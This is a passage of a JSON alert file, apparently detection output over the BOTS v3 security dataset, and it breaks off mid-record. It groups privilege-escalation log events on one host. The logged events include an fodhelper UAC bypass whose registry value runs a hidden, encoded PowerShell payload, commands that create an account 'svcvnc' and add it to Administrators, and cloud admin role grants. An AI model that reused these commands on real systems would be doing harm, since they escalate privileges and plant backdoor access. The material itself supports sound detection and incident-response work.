@@ -1,0 +1,470 @@
+{
+  "alert_id": "botsv3-priv_esc-control",
+  "family": "priv_esc",
+  "host": "FYODOR-L",
+  "source_ip": "199.66.91.253",
+  "time_start": "2018-08-20T10:07:05.000Z",
+  "time_end": "2018-08-20T11:32:12.000Z",
+  "n_matched_events": 14,
+  "signature": "fodhelper launched by PowerShell for UAC bypass",
+  "matched_events": [
+    {
+      "event_id": "ce80849f2c135f9f73f0c888752f57e8ec50b473e88971ed1eece79890b7687a",
+      "timestamp": "2018-08-20T10:07:05.000Z",
+      "index": "botsv3",
+      "source": "WinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "sourcetype": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "host": "FYODOR-L",
+      "source_ip": null,
+      "destination_ip": null,
+      "source_port": null,
+      "destination_port": null,
+      "username": "AzureAD\\FyodorMalteskesko",
+      "http_method": null,
+      "url": null,
+      "uri_path": null,
+      "status_code": null,
+      "command": "\"C:\\Windows\\system32\\fodhelper.exe\" ",
+      "process": "C:\\Windows\\System32\\fodhelper.exe",
+      "parent_process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "signature": "fodhelper launched by PowerShell for UAC bypass",
+      "attack_category": "privilege_escalation",
+      "mitre_techniques": [
+        "T1548.002"
+      ],
+      "tactics": [
+        "privilege-escalation",
+        "defense-evasion"
+      ],
+      "severity": "critical",
+      "event_message": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385F-C22A-43E0-BF4C-06F5698FFBD9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2018-08-20T10:07:05.845696800Z'/><EventRecordID>31930</EventRecordID><Correlation/><Execution ProcessID='10440' ThreadID='2904'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>FYODOR-L.froth.ly</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='UtcTime'>2018-08-20 10:07:05.840</Data><Data Name='ProcessGuid'>{EBF7A186-C441-5B58-0000-001023CAD801}</Data><Data Name='ProcessId'>10164</Data><Data Name='Image'>C:\\Windows\\System32\\fodhelper.exe</Data><Data Name='FileVersion'>10.0.17134.1 (WinBuild.160101.0800)</Data><Data Name='Description'>Features On Demand Helper</Data><Data Name='Product'>Microsoft\u00ae Windows\u00ae Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='CommandLine'>\"C:\\Windows\\system32\\fodhelper.exe\" </Data><Data Name='CurrentDirectory'>C:\\Users\\FyodorMalteskesko\\AppData\\Local\\Packages\\Microsoft.MicrosoftEdge_8wekyb3d8bbwe\\TempState\\Downloads\\</Data><Data Name='User'>AzureAD\\FyodorMalteskesko</Data><Data Name='LogonGuid'>{EBF7A186-8503-5B57-0000-0020B11C0901}</Data><Data Name='LogonId'>0x1091cb1</Data><Data Name='TerminalSessionId'>3</Data><Data Name='IntegrityLevel'>Medium</Data><Data Name=\u2026[truncated]"
+    },
+    {
+      "event_id": "79bd6552f6e3e2aac1d689e1a62ac83df145cc40491d58485892880c62b2a12f",
+      "timestamp": "2018-08-20T10:07:05.000Z",
+      "index": "botsv3",
+      "source": "WinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "sourcetype": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "host": "FYODOR-L",
+      "source_ip": null,
+      "destination_ip": null,
+      "source_port": null,
+      "destination_port": null,
+      "username": null,
+      "http_method": null,
+      "url": null,
+      "uri_path": null,
+      "status_code": null,
+      "command": null,
+      "process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "parent_process": null,
+      "signature": "UAC bypass ms-settings registry command configured",
+      "attack_category": "privilege_escalation",
+      "mitre_techniques": [
+        "T1548.002"
+      ],
+      "tactics": [
+        "privilege-escalation",
+        "defense-evasion"
+      ],
+      "severity": "critical",
+      "event_message": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385F-C22A-43E0-BF4C-06F5698FFBD9}'/><EventID>13</EventID><Version>2</Version><Level>4</Level><Task>13</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2018-08-20T10:07:05.787627100Z'/><EventRecordID>31929</EventRecordID><Correlation/><Execution ProcessID='10440' ThreadID='2904'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>FYODOR-L.froth.ly</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='EventType'>SetValue</Data><Data Name='UtcTime'>2018-08-20 10:07:05.786</Data><Data Name='ProcessGuid'>{EBF7A186-C300-5B58-0000-001007E5CA01}</Data><Data Name='ProcessId'>5588</Data><Data Name='Image'>C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe</Data><Data Name='TargetObject'>HKU\\S-1-12-1-414122663-1107920193-174118301-2815976889_Classes\\ms-settings\\Shell\\Open\\command\\(Default)</Data><Data Name='Details'>C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoP -NonI -W Hidden -c $x=$((gp HKCU:Software\\Microsoft\\Windows Update).Update); powershell -NoP -NonI -W Hidden -enc $x</Data></EventData></Event>"
+    },
+    {
+      "event_id": "6c3d5cfa11e83a58ed7967b56597235222647b87723402f72a3d525e42300101",
+      "timestamp": "2018-08-20T10:07:05.000Z",
+      "index": "botsv3",
+      "source": "WinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "sourcetype": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "host": "FYODOR-L",
+      "source_ip": null,
+      "destination_ip": null,
+      "source_port": null,
+      "destination_port": null,
+      "username": null,
+      "http_method": null,
+      "url": null,
+      "uri_path": null,
+      "status_code": null,
+      "command": null,
+      "process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "parent_process": null,
+      "signature": "UAC bypass ms-settings registry command configured",
+      "attack_category": "privilege_escalation",
+      "mitre_techniques": [
+        "T1548.002"
+      ],
+      "tactics": [
+        "privilege-escalation",
+        "defense-evasion"
+      ],
+      "severity": "critical",
+      "event_message": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385F-C22A-43E0-BF4C-06F5698FFBD9}'/><EventID>13</EventID><Version>2</Version><Level>4</Level><Task>13</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2018-08-20T10:07:05.782084200Z'/><EventRecordID>31928</EventRecordID><Correlation/><Execution ProcessID='10440' ThreadID='2904'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>FYODOR-L.froth.ly</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='EventType'>SetValue</Data><Data Name='UtcTime'>2018-08-20 10:07:05.781</Data><Data Name='ProcessGuid'>{EBF7A186-C300-5B58-0000-001007E5CA01}</Data><Data Name='ProcessId'>5588</Data><Data Name='Image'>C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe</Data><Data Name='TargetObject'>HKU\\S-1-12-1-414122663-1107920193-174118301-2815976889_Classes\\ms-settings\\Shell\\Open\\command\\DelegateExecute</Data><Data Name='Details'>(Empty)</Data></EventData></Event>"
+    },
+    {
+      "event_id": "e4b17fbdf2906a7a528eea540b472862597c4be6b5fd8b741b7b596aaf356f88",
+      "timestamp": "2018-08-20T10:07:06.000Z",
+      "index": "botsv3",
+      "source": "WinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "sourcetype": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "host": "FYODOR-L",
+      "source_ip": null,
+      "destination_ip": null,
+      "source_port": null,
+      "destination_port": null,
+      "username": "AzureAD\\FyodorMalteskesko",
+      "http_method": null,
+      "url": null,
+      "uri_path": null,
+      "status_code": null,
+      "command": "\"C:\\Windows\\system32\\fodhelper.exe\" ",
+      "process": "C:\\Windows\\System32\\fodhelper.exe",
+      "parent_process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "signature": "fodhelper launched by PowerShell for UAC bypass",
+      "attack_category": "privilege_escalation",
+      "mitre_techniques": [
+        "T1548.002"
+      ],
+      "tactics": [
+        "privilege-escalation",
+        "defense-evasion"
+      ],
+      "severity": "critical",
+      "event_message": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385F-C22A-43E0-BF4C-06F5698FFBD9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2018-08-20T10:07:06.024618400Z'/><EventRecordID>31932</EventRecordID><Correlation/><Execution ProcessID='10440' ThreadID='2904'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>FYODOR-L.froth.ly</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='UtcTime'>2018-08-20 10:07:06.021</Data><Data Name='ProcessGuid'>{EBF7A186-C442-5B58-0000-00106CDDD801}</Data><Data Name='ProcessId'>8236</Data><Data Name='Image'>C:\\Windows\\System32\\fodhelper.exe</Data><Data Name='FileVersion'>10.0.17134.1 (WinBuild.160101.0800)</Data><Data Name='Description'>Features On Demand Helper</Data><Data Name='Product'>Microsoft\u00ae Windows\u00ae Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='CommandLine'>\"C:\\Windows\\system32\\fodhelper.exe\" </Data><Data Name='CurrentDirectory'>C:\\Windows\\system32\\</Data><Data Name='User'>AzureAD\\FyodorMalteskesko</Data><Data Name='LogonGuid'>{EBF7A186-8503-5B57-0000-0020981C0901}</Data><Data Name='LogonId'>0x1091c98</Data><Data Name='TerminalSessionId'>3</Data><Data Name='IntegrityLevel'>High</Data><Data Name='Hashes'>MD5=1D1F9E564472A9698F1BE3F9FEB9864B,SHA256=B52FBB99308493A27AAC725CF70721041CDEE6\u2026[truncated]"
+    },
+    {
+      "event_id": "b0ab20ae04c9cc6562d45d8ebdb61051f8c297381318ed3d1429a429d3b67179",
+      "timestamp": "2018-08-20T10:08:17.000Z",
+      "index": "botsv3",
+      "source": "WinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "sourcetype": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "host": "FYODOR-L",
+      "source_ip": null,
+      "destination_ip": null,
+      "source_port": null,
+      "destination_port": null,
+      "username": "svcvnc",
+      "http_method": null,
+      "url": null,
+      "uri_path": null,
+      "status_code": null,
+      "command": "C:\\Windows\\system32\\net1 user /add svcvnc Password123!",
+      "process": "C:\\Windows\\System32\\net1.exe",
+      "parent_process": "C:\\Windows\\System32\\net.exe",
+      "signature": "Local account creation or Administrators membership",
+      "attack_category": "privilege_escalation",
+      "mitre_techniques": [
+        "T1136.001",
+        "T1098"
+      ],
+      "tactics": [
+        "persistence",
+        "privilege-escalation"
+      ],
+      "severity": "critical",
+      "event_message": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385F-C22A-43E0-BF4C-06F5698FFBD9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2018-08-20T10:08:17.261134000Z'/><EventRecordID>31963</EventRecordID><Correlation/><Execution ProcessID='10440' ThreadID='2904'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>FYODOR-L.froth.ly</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='UtcTime'>2018-08-20 10:08:17.254</Data><Data Name='ProcessGuid'>{EBF7A186-C489-5B58-0000-0010C2E7D901}</Data><Data Name='ProcessId'>8116</Data><Data Name='Image'>C:\\Windows\\System32\\net1.exe</Data><Data Name='FileVersion'>10.0.17134.1 (WinBuild.160101.0800)</Data><Data Name='Description'>Net Command</Data><Data Name='Product'>Microsoft\u00ae Windows\u00ae Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='CommandLine'>C:\\Windows\\system32\\net1 user /add svcvnc Password123!</Data><Data Name='CurrentDirectory'>C:\\Windows\\system32\\</Data><Data Name='User'>AzureAD\\FyodorMalteskesko</Data><Data Name='LogonGuid'>{EBF7A186-8503-5B57-0000-0020981C0901}</Data><Data Name='LogonId'>0x1091c98</Data><Data Name='TerminalSessionId'>3</Data><Data Name='IntegrityLevel'>High</Data><Data Name='Hashes'>MD5=AF569DE92AB6C1B9C681AF1E799F9983,SHA256=FFC30745BE3B6C2771FC4B2993CFF50B5226B27\u2026[truncated]"
+    },
+    {
+      "event_id": "26f6cba8bbbd8c850e6e72acf7ff460fbaea374ef67848d6b1155083ef24af9e",
+      "timestamp": "2018-08-20T10:08:17.000Z",
+      "index": "botsv3",
+      "source": "WinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "sourcetype": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "host": "FYODOR-L",
+      "source_ip": null,
+      "destination_ip": null,
+      "source_port": null,
+      "destination_port": null,
+      "username": "svcvnc",
+      "http_method": null,
+      "url": null,
+      "uri_path": null,
+      "status_code": null,
+      "command": "\"C:\\Windows\\system32\\net.exe\" user /add svcvnc Password123!",
+      "process": "C:\\Windows\\System32\\net.exe",
+      "parent_process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "signature": "Local account creation or Administrators membership",
+      "attack_category": "privilege_escalation",
+      "mitre_techniques": [
+        "T1136.001",
+        "T1098"
+      ],
+      "tactics": [
+        "persistence",
+        "privilege-escalation"
+      ],
+      "severity": "critical",
+      "event_message": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385F-C22A-43E0-BF4C-06F5698FFBD9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2018-08-20T10:08:17.247171200Z'/><EventRecordID>31962</EventRecordID><Correlation/><Execution ProcessID='10440' ThreadID='2904'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>FYODOR-L.froth.ly</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='UtcTime'>2018-08-20 10:08:17.242</Data><Data Name='ProcessGuid'>{EBF7A186-C489-5B58-0000-001059E6D901}</Data><Data Name='ProcessId'>9800</Data><Data Name='Image'>C:\\Windows\\System32\\net.exe</Data><Data Name='FileVersion'>10.0.17134.1 (WinBuild.160101.0800)</Data><Data Name='Description'>Net Command</Data><Data Name='Product'>Microsoft\u00ae Windows\u00ae Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='CommandLine'>\"C:\\Windows\\system32\\net.exe\" user /add svcvnc Password123!</Data><Data Name='CurrentDirectory'>C:\\Windows\\system32\\</Data><Data Name='User'>AzureAD\\FyodorMalteskesko</Data><Data Name='LogonGuid'>{EBF7A186-8503-5B57-0000-0020981C0901}</Data><Data Name='LogonId'>0x1091c98</Data><Data Name='TerminalSessionId'>3</Data><Data Name='IntegrityLevel'>High</Data><Data Name='Hashes'>MD5=15534275EDAABC58159DD0F8607A71E5,SHA256=E9739D544EE0D428696036CBD656C41DCC5\u2026[truncated]"
+    },
+    {
+      "event_id": "f1b34a8f0d6c45269275c2047f13909d0cc0fda8a1cc544997c32535d4b8031a",
+      "timestamp": "2018-08-20T10:08:35.000Z",
+      "index": "botsv3",
+      "source": "WinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "sourcetype": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "host": "FYODOR-L",
+      "source_ip": null,
+      "destination_ip": null,
+      "source_port": null,
+      "destination_port": null,
+      "username": "svcvnc",
+      "http_method": null,
+      "url": null,
+      "uri_path": null,
+      "status_code": null,
+      "command": "C:\\Windows\\system32\\net1 localgroup administrators svcvnc /add",
+      "process": "C:\\Windows\\System32\\net1.exe",
+      "parent_process": "C:\\Windows\\System32\\net.exe",
+      "signature": "Local account creation or Administrators membership",
+      "attack_category": "privilege_escalation",
+      "mitre_techniques": [
+        "T1136.001",
+        "T1098"
+      ],
+      "tactics": [
+        "persistence",
+        "privilege-escalation"
+      ],
+      "severity": "critical",
+      "event_message": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385F-C22A-43E0-BF4C-06F5698FFBD9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2018-08-20T10:08:35.338236400Z'/><EventRecordID>31973</EventRecordID><Correlation/><Execution ProcessID='10440' ThreadID='2904'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>FYODOR-L.froth.ly</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='UtcTime'>2018-08-20 10:08:35.317</Data><Data Name='ProcessGuid'>{EBF7A186-C49B-5B58-0000-00105D2ADA01}</Data><Data Name='ProcessId'>5732</Data><Data Name='Image'>C:\\Windows\\System32\\net1.exe</Data><Data Name='FileVersion'>10.0.17134.1 (WinBuild.160101.0800)</Data><Data Name='Description'>Net Command</Data><Data Name='Product'>Microsoft\u00ae Windows\u00ae Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='CommandLine'>C:\\Windows\\system32\\net1 localgroup administrators svcvnc /add</Data><Data Name='CurrentDirectory'>C:\\Windows\\system32\\</Data><Data Name='User'>AzureAD\\FyodorMalteskesko</Data><Data Name='LogonGuid'>{EBF7A186-8503-5B57-0000-0020981C0901}</Data><Data Name='LogonId'>0x1091c98</Data><Data Name='TerminalSessionId'>3</Data><Data Name='IntegrityLevel'>High</Data><Data Name='Hashes'>MD5=AF569DE92AB6C1B9C681AF1E799F9983,SHA256=FFC30745BE3B6C2771FC4B2993CFF50\u2026[truncated]"
+    },
+    {
+      "event_id": "8261fe88b4b56b86045661e80c95e483fbfeeacb9056636bb7a1b79dd2bac869",
+      "timestamp": "2018-08-20T10:08:35.000Z",
+      "index": "botsv3",
+      "source": "WinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "sourcetype": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "host": "FYODOR-L",
+      "source_ip": null,
+      "destination_ip": null,
+      "source_port": null,
+      "destination_port": null,
+      "username": "svcvnc",
+      "http_method": null,
+      "url": null,
+      "uri_path": null,
+      "status_code": null,
+      "command": "\"C:\\Windows\\system32\\net.exe\" localgroup administrators svcvnc /add",
+      "process": "C:\\Windows\\System32\\net.exe",
+      "parent_process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "signature": "Local account creation or Administrators membership",
+      "attack_category": "privilege_escalation",
+      "mitre_techniques": [
+        "T1136.001",
+        "T1098"
+      ],
+      "tactics": [
+        "persistence",
+        "privilege-escalation"
+      ],
+      "severity": "critical",
+      "event_message": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385F-C22A-43E0-BF4C-06F5698FFBD9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2018-08-20T10:08:35.310889100Z'/><EventRecordID>31972</EventRecordID><Correlation/><Execution ProcessID='10440' ThreadID='2904'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>FYODOR-L.froth.ly</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='UtcTime'>2018-08-20 10:08:35.304</Data><Data Name='ProcessGuid'>{EBF7A186-C49B-5B58-0000-00102629DA01}</Data><Data Name='ProcessId'>7532</Data><Data Name='Image'>C:\\Windows\\System32\\net.exe</Data><Data Name='FileVersion'>10.0.17134.1 (WinBuild.160101.0800)</Data><Data Name='Description'>Net Command</Data><Data Name='Product'>Microsoft\u00ae Windows\u00ae Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='CommandLine'>\"C:\\Windows\\system32\\net.exe\" localgroup administrators svcvnc /add</Data><Data Name='CurrentDirectory'>C:\\Windows\\system32\\</Data><Data Name='User'>AzureAD\\FyodorMalteskesko</Data><Data Name='LogonGuid'>{EBF7A186-8503-5B57-0000-0020981C0901}</Data><Data Name='LogonId'>0x1091c98</Data><Data Name='TerminalSessionId'>3</Data><Data Name='IntegrityLevel'>High</Data><Data Name='Hashes'>MD5=15534275EDAABC58159DD0F8607A71E5,SHA256=E9739D544EE0D428696036CBD65\u2026[truncated]"
+    },
+    {
+      "event_id": "1b9d846f2e3599ff13f686ceeca0ab4b2c75365245e03b7ee2a6a92a4658b5b3",
+      "timestamp": "2018-08-20T11:25:15.525Z",
+      "index": "botsv3",
+      "source": "/tenantdomains/froth.ly, null",
+      "sourcetype": "ms:aad:audit",
+      "host": "splunk.froth.ly",
+      "source_ip": null,
+      "destination_ip": null,
+      "source_port": null,
+      "destination_port": null,
+      "username": "klagerfield@froth.ly",
+      "http_method": null,
+      "url": null,
+      "uri_path": null,
+      "status_code": null,
+      "command": null,
+      "process": null,
+      "parent_process": null,
+      "signature": "Azure AD administrator role membership added",
+      "attack_category": "privilege_escalation",
+      "mitre_techniques": [
+        "T1098.003"
+      ],
+      "tactics": [
+        "persistence",
+        "privilege-escalation"
+      ],
+      "severity": "critical",
+      "event_message": "{\"actor\": {\"@odata.type\": \"#Microsoft.ActiveDirectory.DataService.PublicApi.Model.Reporting.AuditLog.ActorUserEntity\", \"ipAddress\": \"<null>\", \"name\": null, \"servicePrincipalName\": null, \"objectId\": \"18af02a7-8541-4209-9dd5-600ab965d8a7\", \"puid\": \"1003BFFDA2E71FF9\", \"userPrincipalName\": \"fyodor@froth.ly\"}, \"activityDateInMillis\": 1534764315525, \"activityOperationType\": \"Assign\", \"tenantId\": \"225e05a1-5914-4688-a404-7030e60f3143\", \"tenantName\": null, \"activityResultDescription\": \"\", \"internalCorrelationId\": null, \"domainName\": null, \"tenantGeolocation\": null, \"actorType\": \"User\", \"targets\": [{\"@odata.type\": \"#Microsoft.ActiveDirectory.DataService.PublicApi.Model.Reporting.AuditLog.TargetResourceUserEntity\", \"objectId\": \"90aaf22f-6e60-48fb-9cca-5fbd8984225e\", \"additionalDetails\": null, \"userSource\": null, \"isPrivileged\": null, \"ipAddress\": null, \"userPrincipalName\": \"klagerfield@froth.ly\", \"modifiedProperties\": [{\"name\": \"Role.ObjectID\", \"oldValue\": null, \"newValue\": \"\\\"412cdb0f-49b2-4b49-82d3-3b35f37361a8\\\"\"}, {\"name\": \"Role.DisplayName\", \"oldValue\": null, \"newValue\": \"\\\"Company Administrator\\\"\"}, {\"name\": \"Role.TemplateId\", \"oldValue\": null, \"newValue\": \"\\\"62e90394-69f5-4237-9190-012177145e10\\\"\"}, {\"name\": \"Role.WellKnownObjectName\", \"oldValue\": null, \"newValue\": \"\\\"TenantAdmins\\\"\"}], \"targetResourceType\": \"User\", \"name\": null, \"puid\": \"1003BFFDA345CB49\"}, {\"modifiedProperties\": [], \"@odata.type\": \"#Microsoft.ActiveDirectory.DataService.PublicApi.Model.Reporting.AuditLog.Targe\u2026[truncated]"
+    },
+    {
+      "event_id": "0da974cc0811669c1ed0d85f9db55b9ca4e0194847ba0894b42b347344b5a3b1",
+      "timestamp": "2018-08-20T11:27:29.000Z",
+      "index": "botsv3",
+      "source": "https://manage.office.com/api/v1.0/225e05a1-5914-4688-a404-7030e60f3143/activity/feed/audit/20180725200703984079383$20180725200703984079383$audit_exchange$Audit_Exchange",
+      "sourcetype": "ms:o365:management",
+      "host": "ip-172-31-36-235",
+      "source_ip": "199.66.91.253",
+      "destination_ip": null,
+      "source_port": 47343,
+      "destination_port": null,
+      "username": "fyodor@froth.ly",
+      "http_method": null,
+      "url": null,
+      "uri_path": null,
+      "status_code": null,
+      "command": null,
+      "process": null,
+      "parent_process": null,
+      "signature": "Compromised identity added members to Discovery Management",
+      "attack_category": "privilege_escalation",
+      "mitre_techniques": [
+        "T1098.003"
+      ],
+      "tactics": [
+        "persistence",
+        "privilege-escalation"
+      ],
+      "severity": "critical",
+      "event_message": "{\"RecordType\": 1, \"CreationTime\": \"2018-08-20T11:27:29\", \"ExternalAccess\": false, \"OriginatingServer\": \"CY4PR17MB1398 (15.20.0973.010)\", \"Version\": 1, \"UserId\": \"fyodor@froth.ly\", \"ResultStatus\": \"True\", \"ObjectId\": \"Discovery Management\", \"SessionId\": \"\", \"OrganizationId\": \"225e05a1-5914-4688-a404-7030e60f3143\", \"Workload\": \"Exchange\", \"Operation\": \"Update-RoleGroupMember\", \"OrganizationName\": \"frothly.onmicrosoft.com\", \"UserType\": 2, \"Id\": \"ec8aaa61-d58b-4bd2-03a7-08d5f269b163\", \"UserKey\": \"1003BFFDA2E71FF9\", \"Parameters\": [{\"Name\": \"Members\", \"Value\": \"bstoll;fyodor;klagerfield\"}, {\"Name\": \"Identity\", \"Value\": \"Discovery Management\"}], \"ClientIP\": \"199.66.91.253:47343\"}"
+    },
+    {
+      "event_id": "ff50d8bf0415e4b2c2b78f19f105fb485f4127180cc90fe6fec32b6f8dc70a84",
+      "timestamp": "2018-08-20T11:32:12.000Z",
+      "index": "botsv3",
+      "source": "WinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "sourcetype": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "host": "FYODOR-L",
+      "source_ip": null,
+      "destination_ip": null,
+      "source_port": null,
+      "destination_port": null,
+      "username": "AzureAD\\FyodorMalteskesko",
+      "http_method": null,
+      "url": null,
+      "uri_path": null,
+      "status_code": null,
+      "command": "\"C:\\Windows\\system32\\fodhelper.exe\" ",
+      "process": "C:\\Windows\\System32\\fodhelper.exe",
+      "parent_process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "signature": "fodhelper launched by PowerShell for UAC bypass",
+      "attack_category": "privilege_escalation",
+      "mitre_techniques": [
+        "T1548.002"
+      ],
+      "tactics": [
+        "privilege-escalation",
+        "defense-evasion"
+      ],
+      "severity": "critical",
+      "event_message": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385F-C22A-43E0-BF4C-06F5698FFBD9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2018-08-20T11:32:12.893853700Z'/><EventRecordID>35290</EventRecordID><Correlation/><Execution ProcessID='10440' ThreadID='2904'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>FYODOR-L.froth.ly</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='UtcTime'>2018-08-20 11:32:12.879</Data><Data Name='ProcessGuid'>{EBF7A186-D8AD-5B58-0000-0010BBCA3D02}</Data><Data Name='ProcessId'>10380</Data><Data Name='Image'>C:\\Windows\\System32\\fodhelper.exe</Data><Data Name='FileVersion'>10.0.17134.1 (WinBuild.160101.0800)</Data><Data Name='Description'>Features On Demand Helper</Data><Data Name='Product'>Microsoft\u00ae Windows\u00ae Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='CommandLine'>\"C:\\Windows\\system32\\fodhelper.exe\" </Data><Data Name='CurrentDirectory'>C:\\Windows\\system32\\</Data><Data Name='User'>AzureAD\\FyodorMalteskesko</Data><Data Name='LogonGuid'>{EBF7A186-8503-5B57-0000-0020981C0901}</Data><Data Name='LogonId'>0x1091c98</Data><Data Name='TerminalSessionId'>3</Data><Data Name='IntegrityLevel'>High</Data><Data Name='Hashes'>MD5=1D1F9E564472A9698F1BE3F9FEB9864B,SHA256=B52FBB99308493A27AAC725CF70721041CDEE\u2026[truncated]"
+    },
+    {
+      "event_id": "fd02a32b0291ec83cfc35b64610fe7fab7828ac1774fce59dd09110277e4161e",
+      "timestamp": "2018-08-20T11:32:12.000Z",
+      "index": "botsv3",
+      "source": "WinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "sourcetype": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "host": "FYODOR-L",
+      "source_ip": null,
+      "destination_ip": null,
+      "source_port": null,
+      "destination_port": null,
+      "username": "AzureAD\\FyodorMalteskesko",
+      "http_method": null,
+      "url": null,
+      "uri_path": null,
+      "status_code": null,
+      "command": "\"C:\\Windows\\system32\\fodhelper.exe\" ",
+      "process": "C:\\Windows\\System32\\fodhelper.exe",
+      "parent_process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "signature": "fodhelper launched by PowerShell for UAC bypass",
+      "attack_category": "privilege_escalation",
+      "mitre_techniques": [
+        "T1548.002"
+      ],
+      "tactics": [
+        "privilege-escalation",
+        "defense-evasion"
+      ],
+      "severity": "critical",
